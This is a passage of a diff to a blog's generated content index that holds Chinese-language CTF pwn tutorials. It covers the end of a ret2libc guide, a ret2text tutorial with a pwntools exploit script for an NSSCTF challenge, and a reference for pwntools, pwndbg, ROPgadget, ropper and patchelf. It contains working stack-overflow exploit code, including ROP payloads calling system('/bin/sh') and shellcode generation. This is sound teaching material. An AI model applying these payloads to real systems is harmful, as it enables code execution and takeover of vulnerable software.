class="string">b&#x27;\x00&#x27;</span>))</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>计算 libc 基地址和目标函数地址</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：使用 LibcSearcher（需要知道 libc 版本）</span></span><br><span class="line">libc = LibcSearcher(<span class="string">&#x27;puts&#x27;</span>, puts_addr)</span><br><span class="line">libc_base = puts_addr - libc.dump(<span class="string">&#x27;puts&#x27;</span>)</span><br><span class="line">system_addr = libc_base + libc.dump(<span class="string">&#x27;system&#x27;</span>)</span><br><span class="line">bin_sh_addr = libc_base + libc.dump(<span class="string">&#x27;str_bin_sh&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用本地 libc（如果题目提供了 libc.so）</span></span><br><span class="line">libc = ELF(<span class="string">&#x27;./libc.so.6&#x27;</span>)</span><br><span class="line">libc_base = puts_addr - libc.symbols[<span class="string">&#x27;puts&#x27;</span>]</span><br><span class="line">system_addr = libc_base + libc.symbols[<span class="string">&#x27;system&#x27;</span>]</span><br><span class="line">bin_sh_addr = libc_base + <span class="built_in">next</span>(libc.search(<span class="string">b&#x27;/bin/sh&#x27;</span>))</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>第二次栈溢出：执行 system(“/bin/sh”)</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">payload2 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload2 += p64(pop_rdi)        <span class="comment"># pop rdi; ret</span></span><br><span class="line">payload2 += p64(bin_sh_addr)    <span class="comment"># system 的参数：&quot;/bin/sh&quot; 的地址</span></span><br><span class="line">payload2 += p64(system_addr)    <span class="comment"># 调用 system</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload2)</span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h3 id="关键技巧">关键技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>泄露函数的选择</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">优先选择 <code>puts</code>、<code>printf</code>、<code>write</code> 等输出函数</li>
+<li class="lvl-5">确保这些函数在程序中已被调用（GOT 表已初始化）</li>
+<li class="lvl-5">注意接收泄露数据时的格式（可能需要 <code>recvuntil</code> 或 <code>recvline</code>）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>返回地址的选择</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">第一次溢出后应返回到 <code>main</code> 函数，以便进行第二次溢出</li>
+<li class="lvl-5">也可以返回到 <code>vuln</code> 函数或其他存在漏洞的函数</li>
+<li class="lvl-5">确保返回后程序不会退出</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>libc 版本确定</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">如果题目提供了 <a href="http://libc.so">libc.so</a>，直接使用</li>
+<li class="lvl-5">如果没有，可以通过泄露多个函数地址，使用 <code>LibcSearcher</code> 或在线工具（如 libc.rip）查询</li>
+<li class="lvl-5">不同版本的 libc 函数偏移不同，必须匹配正确</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>栈对齐问题</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">64位系统调用函数时要求栈16字节对齐</li>
+<li class="lvl-5">如果直接跳转导致未对齐，可以在 <code>system_addr</code> 前加一个 <code>ret</code> gadget</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>onegadget 利用</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">某些情况下，libc 中存在可以直接执行 <code>execve(&quot;/bin/sh&quot;)</code> 的 onegadget</li>
+<li class="lvl-5">使用 <code>one_gadget</code> 工具查找：<code>one_gadget libc.so.6</code></li>
+<li class="lvl-5">如果条件满足，可以直接跳转到 onegadget，无需构造参数</li>
+</ul>
+</li>
+</ol>
+<h3 id="常见问题">常见问题</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>泄露的地址不正确</strong>：检查接收数据的格式，可能需要 <code>ljust(8, b'\x00')</code> 补齐</p>
+</li>
+<li class="lvl-2">
+<p><strong>libc 版本不匹配</strong>：通过泄露多个函数地址确定正确的 libc 版本</p>
+</li>
+<li class="lvl-2">
+<p><strong>栈对齐失败</strong>：在关键跳转前添加 <code>ret</code> gadget 进行栈对齐</p>
+</li>
+<li class="lvl-2">
+<p><strong>无法返回 main</strong>：检查 main 函数地址是否正确，或使用其他可重复利用的函数</p>
+</li>
+</ul>
+<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
+      <categories>
+        <category>CTF</category>
+      </categories>
+      <tags>
+        <tag>pwn</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>Pwn ret2text</title>
     <url>/2025/12/27/Pwn-ret2text/</url>
     <content><![CDATA[<h2 id="攻击原理">攻击原理</h2>
+<h3 id="栈的基本结构">栈的基本结构</h3>
+<p>在程序执行过程中，每个函数调用都会在栈上分配一段内存空间，称为<strong>栈帧（Stack Frame）</strong>。栈帧的结构如下（以64位系统为例）：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">高地址</span><br><span class="line">+------------------+</span><br><span class="line">|   参数区域        |  (函数参数，64位前6个参数通过寄存器传递)</span><br><span class="line">+------------------+</span><br><span class="line">|   返回地址        |  (saved rip, 8字节) ← 关键：控制流劫持的目标</span><br><span class="line">+------------------+</span><br><span class="line">|   保存的rbp       |  (saved rbp, 8字节)</span><br><span class="line">+------------------+</span><br><span class="line">|   局部变量        |  (缓冲区、局部变量等)</span><br><span class="line">+------------------+</span><br><span class="line">低地址</span><br></pre></td></tr></table></figure>
+<h3 id="函数调用与返回机制">函数调用与返回机制</h3>
+<p>当函数被调用时：</p>
+<ol>
+<li class="lvl-3">
+<p><strong>call 指令</strong>：将下一条指令的地址（返回地址）压入栈中</p>
+</li>
+<li class="lvl-3">
+<p><strong>函数序言（prologue）</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">push rbp        ; 保存旧的rbp</span><br><span class="line">mov rbp, rsp    ; 设置新的栈帧基址</span><br><span class="line">sub rsp, 0x30   ; 为局部变量分配空间</span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<p>当函数返回时：</p>
+<ol>
+<li class="lvl-3">
+<p><strong>函数尾声（epilogue）</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">mov rsp, rbp    ; 恢复栈指针</span><br><span class="line">pop rbp         ; 恢复旧的rbp</span><br><span class="line">ret             ; 等价于 pop rip，从栈中弹出返回地址并跳转</span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h3 id="栈溢出原理">栈溢出原理</h3>
+<p><strong>栈溢出</strong>是指向栈上的缓冲区写入超过其分配大小的数据，导致覆盖了栈上的其他数据。</p>
+<p>危险函数示例：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><code>gets(char *s)</code>：不检查输入长度，直接读取到缓冲区</p>
+</li>
+<li class="lvl-2">
+<p><code>scanf(&quot;%s&quot;, buf)</code>：不限制输入长度</p>
+</li>
+<li class="lvl-2">
+<p><code>strcpy(dest, src)</code>：不检查源字符串长度</p>
+</li>
+</ul>
+<p>当缓冲区溢出时，数据会向高地址方向覆盖，依次覆盖：</p>
+<ol>
+<li class="lvl-3">
+<p>局部变量区域的其他变量</p>
+</li>
+<li class="lvl-3">
+<p>保存的 rbp（saved rbp）</p>
+</li>
+<li class="lvl-3">
+<p><strong>返回地址（saved rip）</strong> ← 这是攻击的关键点</p>
+</li>
+</ol>
+<h3 id="ret2text-攻击原理">ret2text 攻击原理</h3>
+<p><strong>ret2text（Return to Text）</strong> 是一种栈溢出利用技术，核心思想是：</p>
+<ol>
+<li class="lvl-3">
+<p><strong>覆盖返回地址</strong>：通过栈溢出，将函数返回地址覆盖为目标函数（通常是后门函数或 <code>system(&quot;/bin/sh&quot;)</code>）的地址</p>
+</li>
+<li class="lvl-3">
+<p><strong>劫持控制流</strong>：当被攻击的函数执行到 <code>ret</code> 指令时：</p>
+<ul class="lvl-2">
+<li class="lvl-5"><code>ret</code> 指令等价于 <code>pop rip</code></li>
+<li class="lvl-5">从栈中弹出我们覆盖的地址到 <code>rip</code> 寄存器</li>
+<li class="lvl-5">程序跳转到我们指定的地址执行</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>执行目标代码</strong>：由于跳转到的是程序中已有的代码段（text段），因此称为 “return to text”</p>
+</li>
+</ol>
+<h3 id="攻击示意图">攻击示意图</h3>
+<p>正常执行流程：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">func() 调用</span><br><span class="line">  ↓</span><br><span class="line">执行函数体</span><br><span class="line">  ↓</span><br><span class="line">ret 指令 → 弹出正常返回地址 → 返回调用者</span><br></pre></td></tr></table></figure>
+<p>ret2text 攻击流程：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">func() 调用</span><br><span class="line">  ↓</span><br><span class="line">gets() 接收超长输入 → 栈溢出</span><br><span class="line">  ↓</span><br><span class="line">覆盖返回地址为目标函数地址</span><br><span class="line">  ↓</span><br><span class="line">ret 指令 → 弹出被覆盖的地址 → 跳转到目标函数</span><br><span class="line">  ↓</span><br><span class="line">执行目标函数（如 system(&quot;/bin/sh&quot;)）</span><br></pre></td></tr></table></figure>
+<h3 id="为什么需要-ret-指令（栈对齐）">为什么需要 ret 指令（栈对齐）</h3>
+<p>在64位系统中，函数调用时要求栈指针 <code>rsp</code> 必须16字节对齐。如果直接跳转到目标函数，栈可能未对齐，导致程序崩溃。</p>
+<p>解决方案：在目标函数地址前先放置一个 <code>ret</code> 指令的地址，这样会先执行一次 <code>pop rip</code>，使栈指针增加8字节，从而满足对齐要求。</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">payload = 填充(offset) + ret_addr + target_func_addr</span><br></pre></td></tr></table></figure>
+<p>执行流程：</p>
+<ol>
+<li class="lvl-3">
+<p>覆盖返回地址为 <code>ret_addr</code></p>
+</li>
+<li class="lvl-3">
+<p>函数返回时执行 <code>ret</code>（<code>pop rip</code>），栈指针 +8</p>
+</li>
+<li class="lvl-3">
+<p>再次执行 <code>ret</code>，弹出 <code>target_func_addr</code> 并跳转</p>
+</li>
+<li class="lvl-3">
+<p>此时栈已对齐，目标函数正常执行</p>
+</li>
+</ol>
 <h2 id="例题">例题</h2>
 <h3 id="玄武杯-2025-ret2text-64">[玄武杯 2025]ret2text 64</h3>
 <p><a href="https://www.nssctf.cn/problem/7304">https://www.nssctf.cn/problem/7304</a><br>
-chechsec:</p>
+chechsec</p>
 <figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">[*] &#x27;/home/huayi/Desktop/pwnexp/blog_ctf/ret2text/[玄武杯 2025]ret2text 64/ret2text1&#x27;</span><br><span class="line">    Arch:     amd64-64-little</span><br><span class="line">    RELRO:    Partial RELRO</span><br><span class="line">    Stack:    No canary found</span><br><span class="line">    NX:       NX enabled</span><br><span class="line">    PIE:      No PIE (0x400000)</span><br></pre></td></tr></table></figure>
 <p>最简单的ret2text, 目标是劫持控制流到hint函数, 漏洞点在于gets函数接收输入造成的栈溢出，其中ret是为了栈平衡。</p>
 <figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">int func()</span><br><span class="line">&#123;</span><br><span class="line">  char v1[48]; // [rsp+0h] [rbp-30h] BYREF</span><br><span class="line"></span><br><span class="line">  puts(&quot;Please enter your name&quot;);</span><br><span class="line">  gets(v1);</span><br><span class="line">  printf(&quot;OK,%s,Nice to meet you!&quot;, v1);</span><br><span class="line">  puts(&quot;Let&#x27;s chat next time.&quot;);</span><br><span class="line">  return puts(&quot;Bye!!!&quot;);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>exp:</p>
+<p>exp</p>
 <figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>, <span class="string">&#x27;sp&#x27;</span>, <span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line">context.update(log_level=<span class="string">&#x27;debug&#x27;</span>, os=<span class="string">&#x27;linux&#x27;</span>, arch=<span class="string">&#x27;amd64&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> <span class="built_in">len</span>(sys.argv) &gt; <span class="number">1</span> <span class="keyword">and</span> sys.argv[<span class="number">1</span>] == <span class="string">&quot;r&quot;</span>:</span><br><span class="line">    io = remote(<span class="string">&#x27;node1.anna.nssctf.cn&#x27;</span>, <span class="number">28319</span>)</span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    io = process(<span class="string">&#x27;./ret2text1&#x27;</span>)</span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&#x27;./ret2text1&#x27;</span>)</span><br><span class="line"></span><br><span class="line">ret_addr = <span class="number">0x000000000040101a</span></span><br><span class="line">hint_addr = elf.symbols[<span class="string">&#x27;hint&#x27;</span>]</span><br><span class="line">success(<span class="string">f&quot;hint addr = <span class="subst">&#123;<span class="built_in">hex</span>(hint_addr)&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;Please enter your name\n&#x27;</span>)</span><br><span class="line"><span class="comment"># offset + saved rbp + ret addr + hint addr</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span>*(<span class="number">0x30</span>+<span class="number">0x8</span>) + p64(ret_addr) + p64(hint_addr)</span><br><span class="line">io.sendline(payload)</span><br><span class="line"></span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
 <h3 id></h3>
 <h2 id="思路总结">思路总结</h2>
+<p>ret2text 是最基础的栈溢出利用技术，核心思想是通过栈溢出覆盖返回地址，将程序控制流劫持到程序中已有的代码段（通常是后门函数或目标函数）。</p>
+<h3 id="攻击步骤">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>检查程序保护机制</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">使用 <code>checksec</code> 检查程序的保护机制</li>
+<li class="lvl-5">关键点：需要 <code>No canary</code>（无栈保护）才能进行栈溢出</li>
+<li class="lvl-5"><code>No PIE</code>（无地址随机化）使得函数地址固定，便于利用</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>定位漏洞点</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">寻找危险函数：<code>gets</code>、<code>scanf</code>、<code>strcpy</code> 等不检查输入长度的函数</li>
+<li class="lvl-5">分析栈结构，确定缓冲区大小和偏移量</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>计算偏移量</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">通过 IDA 或 gdb 分析栈布局</li>
+<li class="lvl-5">偏移量 = 缓冲区大小 + saved rbp（64位为8字节，32位为4字节）</li>
+<li class="lvl-5">例如：<code>char v1[48]</code> 在 <code>[rsp+0h] [rbp-30h]</code>，偏移量为 <code>0x30 + 0x8 = 56</code> 字节</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>获取目标函数地址</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">使用 <code>objdump</code>、<code>readelf</code> 或 pwntools 的 <code>elf.symbols['函数名']</code> 获取</li>
+<li class="lvl-5">确保程序没有 PIE 保护，地址固定</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>构造 payload</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">64位系统需要注意栈对齐问题（16字节对齐）</li>
+<li class="lvl-5">如果目标函数地址不满足对齐要求，可能需要先跳转到 <code>ret</code> 指令（<code>pop rip</code>）进行栈对齐</li>
+<li class="lvl-5">payload 结构：<code>填充字符 * 偏移量 + ret地址（可选）+ 目标函数地址</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>发送 payload 并获取 shell</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">通过栈溢出覆盖返回地址</li>
+<li class="lvl-5">函数返回时，<code>ret</code> 指令会从栈中弹出我们覆盖的地址并跳转</li>
+<li class="lvl-5">成功劫持控制流到目标函数</li>
+</ul>
+</li>
+</ol>
+<h3 id="关键要点">关键要点</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>栈对齐</strong>：64位系统调用函数时要求栈指针 <code>rsp</code> 按16字节对齐，如果直接跳转导致栈未对齐，需要先执行 <code>ret</code> 指令（<code>pop rip</code>）来调整栈指针</p>
+</li>
+<li class="lvl-2">
+<p><strong>偏移量计算</strong>：必须精确计算偏移量，否则无法正确覆盖返回地址</p>
+</li>
+<li class="lvl-2">
+<p><strong>保护机制</strong>：ret2text 需要程序没有 canary 和 PIE 保护，NX 保护不影响（因为跳转到代码段而非栈）</p>
+</li>
+</ul>
 <link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
       <categories>
         <category>CTF</category>
@@ -176,14 +1716,43 @@ chechsec:</p>
     <title>Pwn Tools</title>
     <url>/2025/12/27/Pwn-Tools/</url>
     <content><![CDATA[<h2 id="pwntools">pwntools</h2>
+<p>pwntools 是 CTF Pwn 题最常用的 Python 库，提供了与二进制程序交互、调试、ROP 链构造等功能。</p>
 <h3 id="模板">模板</h3>
 <figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>, <span class="string">&#x27;sp&#x27;</span>, <span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line">context.update(log_level=<span class="string">&#x27;debug&#x27;</span>, os=<span class="string">&#x27;linux&#x27;</span>, arch=<span class="string">&#x27;amd64&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> <span class="built_in">len</span>(sys.argv) &gt; <span class="number">1</span> <span class="keyword">and</span> sys.argv[<span class="number">1</span>] == <span class="string">&quot;r&quot;</span>:</span><br><span class="line">    io = remote(<span class="string">&#x27;&#x27;</span>)</span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    io = process(<span class="string">&#x27;&#x27;</span>)</span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&#x27;&#x27;</span>)</span><br><span class="line"><span class="comment"># exploit</span></span><br><span class="line"></span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
+<h3 id="常用函数">常用函数</h3>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 进程和远程连接</span></span><br><span class="line">io = process(<span class="string">&#x27;./binary&#x27;</span>)           <span class="comment"># 本地进程</span></span><br><span class="line">io = remote(<span class="string">&#x27;host&#x27;</span>, port)          <span class="comment"># 远程连接</span></span><br><span class="line">io = gdb.debug(<span class="string">&#x27;./binary&#x27;</span>, gdbscript)  <span class="comment"># 附加 gdb 调试</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 数据打包和解包</span></span><br><span class="line">p64(<span class="number">0x41414141</span>)                    <span class="comment"># 打包为 64 位小端序</span></span><br><span class="line">p32(<span class="number">0x41414141</span>)                    <span class="comment"># 打包为 32 位小端序</span></span><br><span class="line">u64(data)                          <span class="comment"># 解包 64 位数据</span></span><br><span class="line">u32(data)                          <span class="comment"># 解包 32 位数据</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 发送和接收数据</span></span><br><span class="line">io.send(data)                      <span class="comment"># 发送数据（不换行）</span></span><br><span class="line">io.sendline(data)                  <span class="comment"># 发送数据（带换行）</span></span><br><span class="line">io.sendafter(delim, data)          <span class="comment"># 接收到 delim 后发送</span></span><br><span class="line">io.recv(n)                         <span class="comment"># 接收 n 字节</span></span><br><span class="line">io.recvline()                      <span class="comment"># 接收一行</span></span><br><span class="line">io.recvuntil(delim)                <span class="comment"># 接收到 delim 为止</span></span><br><span class="line">io.interactive()                    <span class="comment"># 进入交互模式</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># ELF 文件操作</span></span><br><span class="line">elf = ELF(<span class="string">&#x27;./binary&#x27;</span>)</span><br><span class="line">elf.symbols[<span class="string">&#x27;main&#x27;</span>]                <span class="comment"># 获取符号地址</span></span><br><span class="line">elf.got[<span class="string">&#x27;puts&#x27;</span>]                    <span class="comment"># 获取 GOT 表地址</span></span><br><span class="line">elf.plt[<span class="string">&#x27;puts&#x27;</span>]                    <span class="comment"># 获取 PLT 表地址</span></span><br><span class="line">elf.bss()                          <span class="comment"># 获取 bss 段地址</span></span><br><span class="line">elf.search(<span class="string">b&#x27;/bin/sh&#x27;</span>)             <span class="comment"># 搜索字符串</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># Shellcode 生成</span></span><br><span class="line">context.arch = <span class="string">&#x27;amd64&#x27;</span></span><br><span class="line">shellcode = asm(shellcraft.sh())   <span class="comment"># 生成 shellcode</span></span><br><span class="line">shellcode = asm(shellcraft.execve(<span class="string">&#x27;/bin/sh&#x27;</span>))</span><br><span class="line"></span><br><span class="line"><span class="comment"># ROP 链构造</span></span><br><span class="line">rop = ROP(elf)</span><br><span class="line">rop.call(<span class="string">&#x27;puts&#x27;</span>, [elf.got[<span class="string">&#x27;puts&#x27;</span>]])</span><br><span class="line">rop.chain()                        <span class="comment"># 生成 ROP 链</span></span><br><span class="line">rop.find_gadget([<span class="string">&#x27;pop rdi&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])  <span class="comment"># 查找 gadget</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 其他工具</span></span><br><span class="line">libc = ELF(<span class="string">&#x27;./libc.so.6&#x27;</span>)</span><br><span class="line">libc.symbols[<span class="string">&#x27;system&#x27;</span>]             <span class="comment"># libc 中的函数地址</span></span><br><span class="line"><span class="built_in">next</span>(libc.search(<span class="string">b&#x27;/bin/sh&#x27;</span>))      <span class="comment"># 搜索字符串</span></span><br></pre></td></tr></table></figure>
+<h2 id="pwndbg">pwndbg</h2>
+<p>pwndbg 是 gdb 的一个增强插件，提供了更友好的界面和强大的堆分析功能。</p>
+<h3 id="打印">打印</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">print *0xAAAA</span><br><span class="line">x /20xg 0xAAAA                    # 以 16 进制格式打印 20 个 8 字节</span><br><span class="line">x /20xw 0xAAAA                    # 以 16 进制格式打印 20 个 4 字节</span><br><span class="line">x /20xb 0xAAAA                    # 以 16 进制格式打印 20 个字节</span><br><span class="line">x /20s 0xAAAA                     # 以字符串格式打印</span><br><span class="line">print *0xAAAA                     # 打印地址处的值</span><br><span class="line">print $rsp                        # 打印寄存器值</span><br></pre></td></tr></table></figure>
+<h3 id="堆">堆</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">vmmap                            # 查看内存映射</span><br><span class="line">heap                             # 显示堆信息</span><br><span class="line">parseheap                        # 解析堆结构</span><br><span class="line">vis                              # 可视化堆块</span><br><span class="line">bins                             # 显示所有 bin</span><br><span class="line">fastbins                         # 显示 fastbin</span><br><span class="line">unsortedbin                      # 显示 unsorted bin</span><br><span class="line">smallbins                        # 显示 smallbin</span><br><span class="line">largebins                        # 显示 largebin</span><br><span class="line">tcache                           # 显示 tcache（glibc 2.26+）</span><br></pre></td></tr></table></figure>
+<h3 id="其他常用命令">其他常用命令</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">context                           # 显示当前上下文（寄存器、栈、代码）</span><br><span class="line">break *0x400000                   # 在地址处下断点</span><br><span class="line">continue                          # 继续执行</span><br><span class="line">nexti                             # 执行下一条汇编指令</span><br><span class="line">stepi                             # 单步进入（会进入函数）</span><br><span class="line">finish                            # 执行到当前函数返回</span><br><span class="line">backtrace                         # 显示调用栈</span><br><span class="line">info registers                    # 显示所有寄存器</span><br><span class="line">disassemble                       # 反汇编当前函数</span><br></pre></td></tr></table></figure>
 <h2 id="patchelf">patchelf</h2>
+<p>patchelf 用于修改 ELF 文件的动态链接器和库依赖，常用于本地调试时使用指定版本的 libc。</p>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">设置动态链接器</span></span><br><span class="line">sudo patchelf --set-interpreter ./ld-2.23.so ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">替换库依赖</span></span><br><span class="line">sudo patchelf --replace-needed libc.so.6 ./libc-2.23.so ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">添加库依赖</span></span><br><span class="line">sudo patchelf --add-needed ./libc-2.23.so ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">查看当前设置</span></span><br><span class="line">patchelf --print-interpreter ./binary</span><br><span class="line">patchelf --print-needed ./binary</span><br></pre></td></tr></table></figure>
 <h2 id="ROPgadget">ROPgadget</h2>
+<p>ROPgadget 用于在二进制文件中搜索 ROP gadget，是构造 ROP 链的重要工具。</p>
+<h3 id="基本用法">基本用法</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">搜索所有 gadget</span></span><br><span class="line">ROPgadget --binary ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">搜索特定指令</span></span><br><span class="line">ROPgadget --binary ./binary --only &quot;pop|ret&quot;</span><br><span class="line">ROPgadget --binary ./binary --only &quot;pop rdi&quot;</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">搜索字符串</span></span><br><span class="line">ROPgadget --binary ./binary --string &quot;/bin/sh&quot;</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">搜索特定字节序列</span></span><br><span class="line">ROPgadget --binary ./binary --opcode &quot;5fc3&quot;  # pop rdi; ret</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">只显示 gadget 地址（不显示指令）</span></span><br><span class="line">ROPgadget --binary ./binary --only &quot;pop|ret&quot; --ropchain</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">生成完整的 ROP 链（如果支持）</span></span><br><span class="line">ROPgadget --binary ./binary --ropchain</span><br></pre></td></tr></table></figure>
+<h3 id="常用选项">常用选项</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">--binary &lt;file&gt;                   # 指定二进制文件</span><br><span class="line">--only &lt;instructions&gt;             # 只显示包含特定指令的 gadget</span><br><span class="line">--string &lt;string&gt;                 # 搜索字符串</span><br><span class="line">--opcode &lt;bytes&gt;                  # 搜索字节序列</span><br><span class="line">--depth &lt;n&gt;                       # 设置搜索深度</span><br><span class="line">--badbytes &lt;bytes&gt;                # 排除包含特定字节的 gadget</span><br></pre></td></tr></table></figure>
 <h2 id="ropper">ropper</h2>
+<p>ropper 是另一个强大的 ROP gadget 搜索工具，功能比 ROPgadget 更强大，支持交互式使用。</p>
+<h3 id="基本用法-2">基本用法</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">启动交互模式</span></span><br><span class="line">ropper</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">在交互模式中搜索</span></span><br><span class="line">search pop rdi                    # 搜索包含 &quot;pop rdi&quot; 的 gadget</span><br><span class="line">search /1/ pop                    # 搜索包含 1 个 pop 的 gadget</span><br><span class="line">search &quot;pop rdi; ret&quot;              # 搜索精确的 gadget</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">命令行模式</span></span><br><span class="line">ropper --file ./binary --search &quot;pop rdi&quot;</span><br><span class="line">ropper --file ./binary --search &quot;pop rdi; ret&quot;</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">生成 ROP 链</span></span><br><span class="line">ropper --file ./binary --chain &quot;execve&quot;</span><br><span class="line">ropper --file ./binary --chain &quot;mprotect&quot;</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">显示所有 gadget</span></span><br><span class="line">ropper --file ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">搜索特定指令</span></span><br><span class="line">ropper --file ./binary --opcode &quot;5fc3&quot;  # pop rdi; ret</span><br></pre></td></tr></table></figure>
+<h3 id="高级功能">高级功能</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">过滤坏字符</span></span><br><span class="line">ropper --file ./binary --badbytes &quot;000a0d&quot;</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">设置搜索深度</span></span><br><span class="line">ropper --file ./binary --depth 5</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">导出 gadget 到文件</span></span><br><span class="line">ropper --file ./binary --output gadgets.txt</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">搜索 syscall gadget</span></span><br><span class="line">ropper --file ./binary --search &quot;syscall&quot;</span><br><span class="line">ropper --file ./binary --search 